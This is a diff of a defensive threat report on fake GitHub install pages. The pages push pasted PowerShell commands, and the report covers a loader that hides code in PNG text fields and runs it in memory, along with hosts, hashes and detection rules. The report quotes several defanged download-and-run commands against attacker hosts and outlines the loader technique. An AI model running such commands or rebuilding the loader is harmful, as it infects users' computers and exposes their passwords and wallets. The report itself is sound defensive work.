@@ -4,132 +4,296 @@ Category: infrastructure-setup-patterns
 Published: 2026-12-26  
 Write-up: https://github.com/scoope3/groundwork/tree/main/cases/fake-github-install-pages
 
-The GitHub repositories in this case offer things like a video editor, a game cheat or a Windows activator, and the README usually holds a button and no command. The button opens a `github.io` page. On 10 of the 35 repositories that page wears a "Verified by GitHub" badge, tells you to pause Windows Defender, and gives you a PowerShell line to paste. On the other 25 it sends you on to a download host.
+A GitHub project offers a design program, a game cheat or a Windows activator, and its README has one button. The button leads to a page that calls itself verified, asks you to pause your virus protection, and gives you one line to paste into PowerShell. That line plays an installation on the screen while it takes hidden code out of a picture and runs it in memory. At the end you see an error message, and nothing was installed that you asked for.
 
-One of those hosts, `gerhodd[.]com`, is on the list of Warden Stealer servers that Gen Digital published in October 2026. Warden Stealer is a rented program that takes saved passwords, cookies and crypto wallets. I did not fetch any of the scripts or downloads, so what they deliver today is not confirmed.
+I read 35 of these repositories on 2026-12-26. The script hosts I tried gave me no script that day. The public records of urlscan.io hold 31 of the scripts, the newest from 2026-12-24, and I read those as text and did not run them. The program they start was not in those records, so what it does is not known.
 
-![diagram from a github readme to an encoded page and then to script hosts or download hosts](images/4dea04bdd87d.png)
+![hand\-drawn diagram from a github readme to an install page\, a script host and nine numbered steps on the visitor\'s computer](images/9942e29d4f32.png)
 
-*The route from the README to the hosts\, with the repositories counted by their page on 2026\-12\-26 UTC*
+*The attack from the README to memory\, as the pages and the first stored script describe it\. Nothing was run*
 
 ## The lure
 
-The repositories were created between 2026-08-19 and 2026-12-09, and nearly all of them had a new commit on 2026-12-25 or 2026-12-26. The names cover paid design programs, game cheats, a Windows activator and also harmless subjects, such as a recipe planner or an ear training app. 15 of them have 40 stars or more, and stars can be bought or faked, so they say nothing about real users.
+The 35 repositories were created between 2026-08-19 and 2026-12-09, each on its own account. The names cover paid design programs and game cheats, and also harmless subjects such as a recipe planner. The README is long and tidy, and near the top stands a picture of a button.
 
-The README is long and tidy. In the newer ones a heading such as "PowerShell Setup Button" or "PowerShell Quick Install" stands above a picture of a button, and the requirements say "Administrator, not required". In 33 of the 35 a scanner that looks for a command in the README finds none. The other two print one, `iex(irm 'hxxps://activation-gateway[.]cc/update/ps-activator')`, and also advise you to turn off real-time protection.
+![github readme for a design program with a large powershell instruction button marked in red](images/4da6460814c4.png)
+
+*The README of one repository on 2026\-12\-26\, cropped\. The red box marks the button that opens the install page*
+
+In 33 of the 35 READMEs there is no command, so a scanner that looks for one finds nothing. The other two print a command and also advise you to turn off real-time protection.
 
 ## The page
 
-The page file on GitHub is almost all encoded text. The text is cut into numbered pieces in hidden elements, and a short script joins them, decodes them with a key and writes the result over the page. Your browser shows a finished page, while a search through the file finds neither the command nor the host.
+The button opens a page on `github.io`. In the page file nearly everything is encoded: numbered pieces of text sit in hidden elements, and a short script joins them, decodes them with a key and writes the finished page over the empty one. A search through the file finds neither the command nor the host.
 
-Decoded, the command page looks like this.
+On 10 of the 35 repositories the decoded page is an install page. The same kind of page also stood on five hosts of its own, one after the other, and urlscan.io took pictures of it there. This one was on `activation-full[.]cc`.
 
-![redrawn install page with a false verified badge\, steps to pause defender and a powershell command](images/1f3d73ee4177.png)
+![install page with a verified badge\, advice to pause real\-time protection and a powershell command\, each marked](images/8596251d4450.png)
 
-*The command page redrawn from its decoded text\, with the names removed\. \(1\) The false badge\. \(2\) The advice to pause Defender\. \(3\) The command*
+*A public scan of activation\-full\[\.\]cc on 2026\-12\-12\. \(1\) The false badge\. \(2\) Pause the protection\. \(3\) The command\. Do not open the address in the picture*
 
-The badge and the numbers beside it are plain text in the page. GitHub does not verify pages like this. On six of these pages the release date still reads `[RELEASE_DATE]`, a gap in the template that nobody filled in.
+The badge, the 354 commits and the two releases are plain text, and GitHub verifies no pages like this. On the `github.io` pages the badge even reads "Verified by GitHub". The advice to pause Defender comes before the command, so whoever follows it has switched off the protection that could have stopped the script.
 
-These are the forms of the command, with the hosts defanged:
+The command has two halves:
 
 ```
-(irm 'hxxps://chilymove[.]net/hex/activation' -TimeoutSec 45)|&('i'+'e'+'x')
-(irm 'hxxps://hidread[.]net/hex/ps-script' -TimeoutSec 45)|&('i'+'e'+'x')
-iex(irm 'hxxps://key-gateway[.]cc/latest/ps')
-irm "hxxps://license-gateway[.]cc/update/ps-release" | &(gcm i*x)
-iex(irm 'hxxps://activation-pro[.]cc/installation/powershell-activator')
+irm "hxxps://activation-gate[.]sbs/update/full" | &(gcm i*x)
 ```
 
-All of them download a script and run it at once. `'i'+'e'+'x'` and `gcm i*x` are two ways to call `iex`, the PowerShell command that runs text as code, without writing the word. Two pages name a second host, `activation-full[.]cc`, in the version of the command for the older command prompt.
+`irm` downloads a text. `gcm i*x` looks up the PowerShell command `iex` without writing its name, and `iex` runs the text as code.
 
-## Redirects
+That command stood on the later page. The 10 repositories whose own page shows a command name five script hosts:
 
-The other pages show a countdown, "Redirecting in 5 seconds", and then open a download host. One copies the look of a GitHub release page instead, with a "Download Release" button.
-
-| Host | Repositories | Kind of page |
+| Host in the command | Repositories | PowerShell command |
 |---|---|---|
-| `activation-tunel[.]xyz` | 14 | countdown and redirect |
-| `gerhodd[.]com` | 7 | countdown and redirect, copy of a GitHub release page |
-| `key-gateway[.]cc` | 3 | shows a command |
-| `release-activator[.]xyz` | 3 | countdown and redirect |
-| `chilymove[.]net` | 3 | shows a command |
-| `license-gateway[.]cc` | 2 | shows a command |
-| `hidread[.]net` | 1 | shows a command |
-| `activation-pro[.]cc` | 1 | shows a command |
-| `unlock-tools[.]org` | 1 | countdown and redirect |
+| `chilymove[.]net` | 3 | `(irm '...')` followed by `&('i'+'e'+'x')` |
+| `key-gateway[.]cc` | 3 | `iex(irm '...')` |
+| `license-gateway[.]cc` | 2 | `irm "..."` followed by `&(gcm i*x)` |
+| `activation-pro[.]cc` | 1 | `iex(irm '...')` |
+| `hidread[.]net` | 1 | `(irm '...')` followed by `&('i'+'e'+'x')` |
 
-Six of the seven `gerhodd[.]com` pages and four of the 14 `activation-tunel[.]xyz` pages use a subdomain such as `prime87[.]gerhodd[.]com` with a short code behind it, probably to count which lure a visitor came from.
+All three forms do the same, and `iex(irm '...')` is the plain one, with the word `iex` written out. One of the `chilymove[.]net` pages and the `hidread[.]net` page also name `activation-full[.]cc`, in their command for the older command prompt. The two READMEs that print a command use the plain form with `activation-gateway[.]cc`.
+
+## The script
+
+The 31 stored scripts date from 2026-11-11 to 2026-12-24 and come from 21 hosts. I opened the first one down to its readable form, and the steps below are from that script.
+
+It starts with a show. Made-up status lines and a progress bar run down the window with random pauses, and the name of the computer and the user appear among them. After that the script downloads a picture from its own host.
+
+A PNG picture is a chain of blocks, and some of them, named `tEXt`, may carry plain text such as a title or an author. A picture viewer ignores them. The script walks through the picture block by block and collects those text fields until it reaches the last block, `IEND`.
+
+![code editor with a powershell loop that reads a png picture block by block\, the text field test marked](images/e574dcc42dad.png)
+
+*Lines 28 to 45 of the first stored script\, opened to readable text\. The red bar marks the test for the text fields of the picture\. Bar and note added*
+
+The fields hold numbered pieces of two things. One set, joined together, is an encoded program. The other set is source code in C#. Windows PowerShell can compile such code itself with the command `Add-Type`, and the script uses that to build a small class with a new random name on your computer.
+
+![code editor with powershell lines that name\, compile and call a class\, the compile line marked](images/d65dee619e87.png)
+
+*Lines 60 to 67 of the same script\. The red bar marks the line that compiles the C\# code\. Bar and note added*
+
+The script then calls the new class and hands it the decoded program, which stays in memory. The script itself saves no file, so a search of the disk for a downloaded program would probably find nothing. The last thing on the screen is an error message.
+
+All 31 scripts read the text fields of a picture up to `IEND`, and no two of them are the same file. The 26 up to 2026-12-16 use `Add-Type` for the last step. In the five from 2026-12-18 on, that command is gone. They put the code together in memory with the .NET classes for dynamic assemblies and call Windows functions through `GetDelegateForFunctionPointer`, with names such as `VirtualAlloc` cut into halves. The compiler `csc.exe` has no part in that, so a rule that waits for it misses the newer version.
+
+A second look at a script address soon after the first got a short web page and no script, so each script was probably made for one visitor. That web page is the same file of 214 bytes on 22 script hosts, which makes it a good thing to search for.
 
 ## Infrastructure
 
+### Install hosts
+
+The title of the install page is the same on every host, so this search on urlscan.io lists its public scans:
+
+```
+page.title:"PowerShell / Installer - Install"
+```
+
+On 2026-12-26 it gave 155 public scans on five hosts:
+
+| Install page on | First scan | Last scan |
+|---|---|---|
+| `activation-gateway[.]cc` | 2026-11-15 | 2026-11-17 |
+| `release-activation[.]cc` | 2026-11-20 | 2026-11-23 |
+| `private-installer[.]cc` | 2026-11-23 | 2026-11-29 |
+| `file-loader[.]cc` | 2026-12-01 | 2026-12-01 |
+| `activation-full[.]cc` | 2026-12-01 | 2026-12-12 |
+
+The page looks the same on all of them, and the host in the command changes.
+
+![two crops of the same command box from november and december with a different host marked in each](images/869c0811085a.png)
+
+*The same command box in two public scans\, dates added above\. The red boxes mark the host\. Do not open the addresses in the picture*
+
+### Script hosts
+
+The web page that a second visitor gets leads to the script hosts. This search looks for its SHA-256:
+
+```
+hash:f1e735b1481ebdb0cfc80c453eac138839b27e66c5c8f0a4ef381e083474443d
+```
+
+It gave 68 scans on 22 hosts, and `cdn[.]gateway-activation[.]cc` from the November pages comes before them:
+
+| Script host | First scan | Last scan |
+|---|---|---|
+| `cdn[.]gateway-activation[.]cc` | 2026-11-13 | 2026-11-17 |
+| `tunnel-activation[.]cc` | 2026-11-20 | 2026-11-23 |
+| `activator-tunnel[.]cc` | 2026-11-23 | 2026-11-24 |
+| `tunnel-release[.]cc` | 2026-11-26 | 2026-11-27 |
+| `tunnel-latest[.]cc` | 2026-11-28 | 2026-12-01 |
+| `tunnel-release[.]sbs` | 2026-12-01 | 2026-12-02 |
+| `tunnel-gateway[.]sbs` | 2026-12-03 | 2026-12-07 |
+| `activation-full[.]sbs` | 2026-12-04 | 2026-12-05 |
+| `release-activation[.]sbs` | 2026-12-07 | 2026-12-08 |
+| `file-loader[.]sbs` | 2026-12-07 | 2026-12-08 |
+| `tunnel-gateway[.]cfd` | 2026-12-08 | 2026-12-10 |
+| `tunnel-release[.]lol` | 2026-12-11 | 2026-12-12 |
+| `license-gateway[.]sbs` | 2026-12-11 | 2026-12-14 |
+| `activation-gate[.]sbs` | 2026-12-12 | 2026-12-14 |
+| `tunnel-enable[.]sbs` | 2026-12-14 | 2026-12-16 |
+| `keyhole-tunnel[.]sbs` | 2026-12-14 | 2026-12-16 |
+| `gwtunnel[.]sbs` | 2026-12-16 | 2026-12-16 |
+| `tunnelfiles[.]sbs` | 2026-12-17 | 2026-12-21 |
+| `pwload[.]sbs` | 2026-12-18 | 2026-12-18 |
+| `key-release[.]sbs` | 2026-12-18 | 2026-12-21 |
+| `tunnel-silent[.]sbs` | 2026-12-22 | 2026-12-23 |
+| `tunnel-pw[.]sbs` | 2026-12-22 | 2026-12-24 |
+| `tunnel-exec[.]sbs` | 2026-12-24 | 2026-12-24 |
+
+The nine hosts scanned between 2026-11-20 and 2026-12-08, before `tunnel-gateway[.]cfd`, stood on one server, `150[.]241[.]66[.]170`. Most of the later ones used addresses that begin with `144[.]31[.]221`. These are days of public scans, so a host can have been in use for longer. No host was seen for more than five days, and a block list that holds only the script hosts is soon out of date.
+
+No public scan shows which pages lead to the hosts after 2026-12-12. The scripts there are of the same make, so the campaign was probably still running on 2026-12-24. The command itself was seen for 11 of the 23 hosts, up to `activation-gate[.]sbs`. The other 12 are tied by the 214-byte page.
+
+### Doors
+
+Many of the scans reached the install page through another host. They show `gerhodd[.]com`, `unlock-tools[.]org`, `unlock-tool[.]cc`, `activation-suite[.]xyz`, `activation-gateway[.]com`, `activator-release[.]xyz` and `release-activator[.]xyz` passing the visitor on. For `private-installer[.]cc` it was nearly always a subdomain of `gerhodd[.]com` with a short random path, such as `delta[.]gerhodd[.]com`.
+
+The page files of the other 25 repositories do the same job. In 24 of them a countdown runs and then opens a host, and one copies a GitHub release page with a download button. They lead to `activation-tunel[.]xyz` (14 repositories), `gerhodd[.]com` (7), `release-activator[.]xyz` (3) and `unlock-tools[.]org` (1). At least four of the 25 pages were not served on 2026-12-26. GitHub is not the only way in, because two addresses under `edgeone[.]dev` also led to `activator-release[.]xyz` in December.
+
+### History
+
+GitHub keeps every earlier version of a page file, and each version can be decoded like the current one. The older versions name three more hosts from before November: `unlocktool[.]click`, `pandoramods[.]top` and `sunnyscript[.]top`.
+
+![hand\-drawn board of hosts named in page files\, hosts that showed the install page and 23 script hosts with dates](images/8bede63b6cdc.png)
+
+*The hosts of this case by role\. Left\: days from commit dates in 16 repositories\. Right\: days of public scans\. The marks give the status on 2026\-12\-26*
+
+The person who makes a commit also sets its date. In 19 of the 35 repositories at least one version is dated before the repository was created or before the host in it was registered, so I left the dates of those 19 out.
+
+Two more accounts with such pages show the changes most clearly. Between 2026-11-05 and 2026-12-09 their page files were changed ten times each, and the second account followed the first within two to seven minutes, probably by script.
+
+![github commit list of an index file with changes from november 9 to december 9\, the last one marked](images/3a8f87eabbaa.png)
+
+*Part of the version list of one page file on GitHub\. The red box marks the change to verify\-node\[\.\]cc\. Account names covered*
+
+The last change, on 2026-12-09, put `verify-node[.]cc` into both files. That is the main host of the case [github-lure-page-hops](../github-lure-page-hops/), where a page asks for a human check before it shows a command. So the same two accounts served first the hosts of this case and then a host of that one. Nine of the 35 accounts also have another repository whose page leads to `bot-protect[.]cc` or `verify-node[.]cc`, and `activation-gateway[.]com`, a host of that case, passed visitors on to the install page here.
+
+### Second branch
+
+Some of the command pages name `chilymove[.]net` or `hidread[.]net`, and their scripts work in another way. The one from `chilymove[.]net` fetches a second script with a token that works once and runs it from memory. The one from `hidread[.]net` saves a program in the temporary folder and starts it in a hidden window. Both hosts stood on one server in November and use the same form of address, so they probably belong together. `giafroge[.]biz` stood on that server too. Two repositories name one of these hosts and `activation-full[.]cc` on the same page, so the pages use both branches.
+
 ### Warden
 
-Three things point to Warden Stealer, and none of them settles it.
+`gerhodd[.]com` is on the list of Warden Stealer servers that Gen Digital published in October 2026. Warden Stealer is a rented program that takes saved passwords, cookies and crypto wallets.
 
-- `gerhodd[.]com` is in the server list that Gen Digital published with its analysis of Warden Stealer on 2026-10-08 (GitHub repository gendigitalinc/ioc). The analysis names cracked software and game cheats as ways it spreads, and does not mention GitHub pages.
-- Cynet described the pasted commands that lead to Warden on 2026-12-02 ("Warden Stealer Changes Up ClickFix Kits"). The November form there has the same 45 second limit and the same `&('i'+'e'+'x')` as the `chilymove[.]net` and `hidread[.]net` lines here, and an earlier one has a path that starts with `/hex/`. Other people can copy a command, so this shows a shared kit at most.
-- The GitHub user R3DPL4N3 took one such repository apart in November 2026 (repository regcool-enhancer-analyse). Versions of its page led to `gerhodd[.]com`, `activation-gateway[.]cc` and `activation-full[.]cc`. The program analysed there is not in Gen's list of files, and the write-up does not name a family.
+![code editor with a list of defanged hosts\, the line with gerhodd marked](images/b310e6c24cbd.png)
 
-### The older case
+*Lines 120 to 132 of the Warden Stealer list in Gen Digital\'s public repository\, shown in an editor\. The red bar is added*
 
-These repositories very likely belong with [github-lure-page-hops](../github-lure-page-hops/). `activation-gateway[.]cc` is a host of that case, and the two READMEs with a command name it. It also used the same path, `/update/ps-release`, as `license-gateway[.]cc` does here. The button of one more README opens the page of a repository that is already listed in that case. Four of the accounts in this case also have a second repository whose page leads to `bot-protect[.]cc` or `verify-node[.]cc`, two more hosts of that case, and the READMEs share headings with many of its December repositories. The page there asks for a human check before it shows a command, and here the command is in the page itself.
+The entry names a host and proves nothing about the program behind these pages. Two more reports point the same way without settling it. On 2026-12-02 Cynet described pasted commands that lead to Warden, and the November form there has the same 45 second limit and the same `&('i'+'e'+'x')` as the `chilymove[.]net` and `hidread[.]net` commands here. The GitHub user R3DPL4N3 took apart a similar repository in November (regcool-enhancer-analyse), and its page led to three of the hosts in this case. That write-up names no family.
 
-### Accounts
+### Status
 
-The 35 repositories belong to 35 accounts. At least 16 of these accounts have older projects of another kind, such as course work and small websites, some from 2021 to 2023. On one account the front page of a web project from September is now an encoded page that leads to a host of the older case, and the last change there was on 2026-12-12. That fits accounts taken over from their owners, so treat an owner as a possible victim.
+Most of the hosts are off. A hold in a registration record means that the registrar or the registry has taken the name out of the DNS, so it leads nowhere.
+
+![text editor with registration records of seven hosts\, the line of activation\-tunel with a server hold marked](images/9ec1fb985817.png)
+
+*Seven registration records looked up on 2026\-12\-26\, one per line\, shown in an editor\. The red bar marks a hold by the registry\. Bar and note added*
+
+On 2026-12-26 a hold stood on `activation-tunel[.]xyz`, `release-activator[.]xyz`, `activator-release[.]xyz`, `key-gateway[.]cc`, `activation-pro[.]cc`, `activation-gateway[.]cc`, `chilymove[.]net`, `giafroge[.]biz`, `unlocktool[.]click`, `pandoramods[.]top`, `release-activation[.]cc`, `private-installer[.]cc`, `file-loader[.]cc`, `activation-suite[.]xyz`, `unlock-tool[.]cc` and 19 of the 23 script hosts in the table. `gerhodd[.]com`, `activation-full[.]cc`, `license-gateway[.]cc`, `hidread[.]net`, `gateway-activation[.]cc`, `pwload[.]sbs`, `tunnel-pw[.]sbs` and `tunnel-silent[.]sbs` were still registered without one. The last two were first seen on 2026-12-22, so treat them as working. For `sunnyscript[.]top` and `unlock-tools[.]org` the registry gave no answer.
+
+I tried six older script addresses in a sandbox that day, and none of the three `.sbs` hosts just named. Four of the names had no address, `license-gateway[.]cc` refused with an error page, and one try gave no usable result. The lure pages I loaded were mostly still up, and a new host needs only one more commit.
+
+### Reach
+
+There is no count of victims. 15 of the 35 repositories have 40 stars or more, which can be bought or faked, and GitHub shows page views only to the owner. The search `domain:gerhodd[.]com`, and the same for the other hosts, turned up 19 more GitHub accounts whose pages led to them, and 17 of those accounts were gone on 2026-12-26.
+
+At least 16 of the 35 accounts have older projects of another kind, such as course work and small websites. That fits accounts taken over from their owners, so treat an owner as a possible victim.
 
 ## Recap
 
-1. The README has a picture of a button, and in nearly all of them no command.
-2. The button opens a `github.io` page, and the text of that page is encoded in the file.
-3. The page claims to be verified by GitHub and asks you to pause Windows Defender.
-4. You paste a line that downloads a script and runs it, or the page sends you to a download host.
-5. One of the hosts is on Gen Digital's list of Warden Stealer servers, and the final program was not seen here.
+1. A README shows one button and usually no command.
+2. The button opens an encoded page, which shows a command or passes you on to the install page.
+3. The page claims to be verified and asks you to pause real-time protection.
+4. You paste one line, and it downloads a script and runs it.
+5. The script plays an installation and downloads a picture from the same host.
+6. It takes C# code and an encoded program out of the text fields of the picture.
+7. It compiles the code on your computer, or since 2026-12-18 builds it in memory, then runs the program and shows an error.
 
 ## Detection
 
-The rows come from the decoded pages and the READMEs. None of the commands was run. The first row catches only the version for the older command prompt, because the other one is pasted into a PowerShell window that is already open. For that one you need script block logging. The proxy row needs a proxy that can read encrypted traffic.
+The rows come from reading the pages and the scripts. None of them is proven on recorded events, so test them on your own logs first.
 
-| Where to look | What to look for |
-|---|---|
-| Process creation | `powershell.exe` started with `-NoProfile -ExecutionPolicy Bypass -Command` and a line that contains `irm` and one of the paths below |
-| PowerShell script block logs (event 4104) | `-TimeoutSec 45)` followed by `&('i'+'e'+'x')`, `&(gcm i*x)`, or `iex(irm '` with one of the paths below |
-| Web proxy | PowerShell requests for `/hex/activation`, `/hex/ps-script`, `/latest/ps`, `/update/ps-release`, `/update/ps-script`, `/update/ps-activator` or `/installation/powershell-activator` |
-| DNS | Any host in the indicator list, and any subdomain of `gerhodd[.]com` or `activation-tunel[.]xyz` |
-| Defender logs (event 5001) | Real-time protection switched off shortly before one of the rows above |
-| Run box history | `RunMRU` in the registry shows `cmd` when someone followed the second set of steps |
-| GitHub Pages files | An `index.html` with a title such as "Screen", "Welcome" or "App", numbered hidden elements and one script that calls `atob` and usually `document.write` |
+| Log | Field | What to look for |
+|---|---|---|
+| PowerShell operational log, event 4104 (script block logging) | `ScriptBlockText` | `tEXt` and `IEND` together with `Add-Type`, or with `GetDelegateForFunctionPointer` and `DefineDynamicAssembly` for the version since 2026-12-18. A long script is split over several events with one `ScriptBlockId`, so join them first |
+| PowerShell operational log, event 4104 | `ScriptBlockText` | `irm` followed by `&(gcm i*x)` or `&('i'+'e'+'x')`. Also `iex(irm '` with one of the paths in the proxy row, such as `/latest/ps`, `/installation/powershell-activator`, `/update/ps-activator`, `/update/ps-release` or `/update/ps-script`. Honest installers use `iex(irm` too, so it needs the path |
+| Sysmon event 1, or Security event 4688 | `Image` and `ParentImage`, or `NewProcessName` and `ParentProcessName` | `csc.exe` started by `powershell.exe` within a minute or so of a download by the same PowerShell. Honest scripts use `Add-Type` too. PowerShell 7 compiles without `csc.exe`, and so does the version since 2026-12-18 |
+| Sysmon event 1, or Security event 4688 with command lines | `CommandLine` | `powershell -NoProfile -ExecutionPolicy Bypass -Command` with `irm` and one of the paths below |
+| Sysmon event 22, or DNS logs | `QueryName` | A host from the indicator list or a subdomain of it, asked for by `powershell.exe` |
+| Web proxy that reads encrypted traffic | URL | The paths `/update/files`, `/update/latest`, `/update/v1`, `/update/v2`, `/update/v3`, `/update/full`, `/update/version`, `/update/release`, `/update/install`, `/update/setup`, `/update/activator`, `/update/ps-release`, `/update/ps-script`, `/update/ps-activator`, `/hex/activation`, `/hex/ps-script`, `/latest/ps` and `/installation/powershell-activator`, and a PNG under `/i/` fetched by PowerShell |
+| Defender operational log, event 5001 | Event ID | Real-time protection switched off shortly before one of the rows above |
+
+A command pasted into a PowerShell window that is already open leaves no new process with that command line. For that case you need script block logging.
 
 ## Defense
 
 **If you pasted the line**
 
-- Take the computer off the network, and turn Defender back on.
+- Take the computer off the network and turn real-time protection back on.
 - From another device, change the passwords saved in your browsers and sign out of all sessions. Move crypto funds to a new wallet.
-- Treat the computer as compromised and set it up again. The scripts were not read, so there is no list of files to remove.
+- Set the computer up again. The program ran in memory and is not known, so there is no list of files to remove, and the error message does not mean that it failed.
 
 **For defenders**
 
-- Block the hosts in the indicator list, with their subdomains.
-- Manage Defender centrally with tamper protection on, and take away local admin rights where you can, so that people cannot switch it off because a page says so.
-- Tell people that GitHub puts no "Verified by GitHub" badge on `github.io` pages, and that a page which asks them to switch off protection first is a warning sign.
+- Block the hosts in the indicator list with their subdomains. `gerhodd[.]com` and `activation-full[.]cc` lasted longer than the script hosts and were still registered on 2026-12-26.
+- Switch on script block logging, and manage Defender centrally with tamper protection, so that people cannot pause it because a page says so.
+- Tell people that GitHub puts no badge like this on a page, and that an installer which asks for the protection to be paused first is a warning sign.
 
 **If you own one of these repositories**
 
 - Change your GitHub password, turn on two-factor sign-in, and remove access tokens, SSH keys and apps you do not know. Then delete the repository and check your other projects for a changed `index.html`.
 
+## Scripts
+
+These are the 31 stored scripts. Every one is a different file, so the hashes help only to match old finds.
+
+| Day | Host | SHA-256 |
+|---|---|---|
+| 2026-11-11 | `activation-pro[.]cc` | `00942be69e8f9ed89f3a9f2f18d42a398fb9a3ab0f4050622a8fd5dd0708e25f` |
+| 2026-11-12 | `activation-pro[.]cc` | `29e7be674284d6a396ed0f2f8f251c1b61520702ad55d4e54be5c9aea9a8d89f` |
+| 2026-11-13 | `cdn[.]gateway-activation[.]cc` | `90f0b74fe9ef4141cfb90a6ae5df06e33c20f54432981ad38c74f38b7dcde4cf` |
+| 2026-11-15 | `cdn[.]gateway-activation[.]cc` | `77fabaf55a80d5168dd3214f00fb26b67b1a10cf7be6a63702f38df7f649b597` |
+| 2026-11-17 | `cdn[.]gateway-activation[.]cc` | `ea3f5ecaf0a6212e3a1eb41dcc33a9c63be4894f1f9013211490e59033e056bb` |
+| 2026-11-21 | `tunnel-activation[.]cc` | `6f7cb173825b3b10e3a00351b790ad18341a2f789052379ad574657127bee9f3` |
+| 2026-11-21 | `tunnel-activation[.]cc` | `d45b85eba1133980fdbca7233bd6976ade900477f127799c59cce2b3fbc88535` |
+| 2026-11-22 | `tunnel-activation[.]cc` | `9d4ca23fd24b92f15a0683f857ead103fa80e5e0d58f9d3fa6d6cdd675a01772` |
+| 2026-11-23 | `activator-tunnel[.]cc` | `cee9d97bd4ec61c3179ac697086a0ed798db2707eb1e77c38f4c8d817608a347` |
+| 2026-11-27 | `tunnel-release[.]cc` | `a83c154953d943893c9fdc4afc42edc58b3768fb82a5725511dd5000ef940605` |
+| 2026-11-28 | `tunnel-latest[.]cc` | `cfe6d6cdc1058607899e230737cf0bc222fe18c376594e39daf01021c13b6a95` |
+| 2026-12-01 | `tunnel-release[.]sbs` | `48425ecce85648f06a29e408cb3b019dafcef5d91fd9f4706483f3668b0b8d1f` |
+| 2026-12-04 | `activation-full[.]sbs` | `81bd0b03ce3781f8f0c4da1c1060d0e3ea7d9871552bbb22b669c20dcc247174` |
+| 2026-12-04 | `tunnel-gateway[.]sbs` | `6fab07856cc18f3ccc9f928751aa566a0a2637d4f4e4cbb9d6f324c4c84fc522` |
+| 2026-12-07 | `file-loader[.]sbs` | `0e7e1409ae562dcceb3da2e1480de8799faf818f0a92766b0faf1f519534dc02` |
+| 2026-12-07 | `release-activation[.]sbs` | `83bd322bc6d05d67ebaaa0966dba073f8403cb56752d00c78b1822062805406c` |
+| 2026-12-08 | `tunnel-gateway[.]cfd` | `12902d7814076e8d0c2a26dbb69d3e3efa03edf2f045012e3ef584ab9b181d49` |
+| 2026-12-09 | `tunnel-gateway[.]cfd` | `19efc4b79b6fc30f71dfca2a17ba8c29fdb2649c921dd9395f53dfdaf02031b9` |
+| 2026-12-11 | `license-gateway[.]sbs` | `37c22297043998d43c9d0045b9cf9a44fb0d7f50d0aea6698061b928b1f0442b` |
+| 2026-12-11 | `tunnel-release[.]lol` | `3ba82bfda151a5961b266f57462fadb527a91b2b93ae1833b4ecfe78757e6ec3` |
+| 2026-12-12 | `activation-gate[.]sbs` | `d9b4889e9cbf78dd2c86683514823f432632e4a8fdf1720016b298bebde37c27` |
+| 2026-12-13 | `activation-gate[.]sbs` | `d91080356fd7df86ed221e751e9add499db06522c635b73bdca652adf7184294` |
+| 2026-12-14 | `keyhole-tunnel[.]sbs` | `afeb1951a03716cd7c4fc66c15fdb0b44c43db7a73573e8197dd21814caff598` |
+| 2026-12-14 | `tunnel-enable[.]sbs` | `8df343c31d6a650b3e5dbcbff190855a652c78a5e89242530f58ffd152f9033d` |
+| 2026-12-15 | `tunnel-enable[.]sbs` | `93fd688d1605d155d2d6df05ba8703aca08a6560107d29fb0e3db849eedb02e5` |
+| 2026-12-16 | `tunnel-enable[.]sbs` | `aeb0f50daed26de4288898006dc54b58d17152e712f3f5296c959472a74642e9` |
+| 2026-12-18 | `key-release[.]sbs` | `553e38bd370650f43c2099c7eade78c4663a22850702dd17183624484f937e4b` |
+| 2026-12-21 | `key-release[.]sbs` | `bcaa7cb879167cb585d6f25ce339a143ea95aa316e51d237dbbbf5676bacc60f` |
+| 2026-12-22 | `tunnel-pw[.]sbs` | `4cafd46e2d15ce0115b5195fa61858eaf6cb250ac96b7a79512f97d1c61b4afe` |
+| 2026-12-22 | `tunnel-silent[.]sbs` | `285730b3844337aeac0a16cf46a6ce6a7395d4e57a756b02f865dea062f97708` |
+| 2026-12-24 | `tunnel-exec[.]sbs` | `3d0c9ed62eca7d997954eb3f7a688655e24384c13fcc1686cace17b9dae05e2f` |
+
 ## Unknowns
 
-I read the repositories and the page files and opened none of the hosts. What the scripts do, whether every host leads to the same program and whether that program is Warden Stealer is not known. The tie to Warden rests on other people's reports.
+The hidden program is the biggest gap. None of the pictures is in the public records and the hosts I tried no longer give them out, so I can't say what it does or whether it is Warden Stealer. I don't know either whether every door leads to the same program.
 
-A server that is on a list in October can have another use in December. Nothing here shows who runs the pages, and nobody is named.
-
-The list is not complete. It holds the pages that could be decoded, and the hosts on a page can change with any commit. There is no figure for how many people ran a command.
+Nothing here shows who runs the pages. The early commit dates have no explanation yet. The list of repositories is not complete, because it holds only pages that could be decoded, and the host on a page can change with any commit.
 
 ## Notes
 
+- Script hosts are the ones a command downloads from. Forwarding hosts pass a visitor on, and the five install hosts showed the install page themselves.
+- `unlocktool[.]click`, `pandoramods[.]top` and `sunnyscript[.]top` are named in older page files only. What they did was not checked.
 - The `linked_to` column of `indicators.csv` gives the host each page led to on 2026-12-26 UTC. It is empty for the three repositories whose README does not link to their own page.
-- `gerhodd[.]com` has two roles, as a download host read from the pages and as a server reported by Gen Digital. That second role was not checked here.
+- `gerhodd[.]com` was read in Gen Digital's list. Whether it works as a Warden server was not tested.
 - Subdomains have rows of their own where a page named them.
 
 ## Indicators
